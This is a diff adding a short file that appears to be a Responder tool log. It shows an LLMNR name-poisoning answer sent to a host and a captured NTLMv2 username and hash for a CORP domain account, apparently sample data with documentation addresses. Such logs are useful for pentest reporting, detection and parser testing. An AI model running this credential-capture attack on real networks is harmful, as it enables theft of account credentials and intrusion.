@@ -1,0 +1,11 @@
+[*] Sponsor Responder: https://paypal.me/PythonResponder
+[*] Version: Responder 3.1.5.0
+[*] Author: Laurent Gaffie, <lgaffie@secorizon.com>
+[*] To kill this script hit CTRL-C
+
+[+] Listening for events...
+
+[*] [LLMNR]  Poisoned answer sent to 192.0.2.41 for name fileserv
+[SMB] NTLMv2-SSP Client   : 192.0.2.41
+[SMB] NTLMv2-SSP Username : CORP\alice.ward
+[SMB] NTLMv2-SSP Hash     : alice.ward::CORP:1122334455667788:0123456789ABCDEF0123456789ABCDEF:0101000000000000
